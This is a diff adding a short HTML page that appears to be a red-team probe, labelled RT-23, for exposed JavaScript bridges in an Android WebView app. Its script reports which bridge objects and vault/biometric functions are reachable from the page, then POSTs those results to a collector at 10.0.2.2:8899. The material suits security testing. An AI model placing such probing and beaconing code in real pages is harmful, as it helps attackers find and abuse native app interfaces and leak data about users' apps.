@@ -1,0 +1,23 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8" /><title>JS Bridge Exposure Probe (RT-23)</title></head>
+<body>
+  <h1>RT-23 Bridge Probe</h1>
+  <pre id="out">probing...</pre>
+  <script>
+    const payload = {
+      fn: typeof window.__androidCodeAuthenticateVaultBiometric,
+      bridge: typeof window.AndroidCodeBridge,
+      bridgeAlt: typeof window.AndroidCodeJsBridge,
+      keys: Object.keys(window).filter(k => /android|vault|bridge|zcode/i.test(k)),
+      origin: location.origin,
+    };
+    document.getElementById('out').textContent = JSON.stringify(payload, null, 2);
+    fetch('http://10.0.2.2:8899/x?probe=rt23', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(payload),
+    }).catch(() => {});
+  </script>
+</body>
+</html>
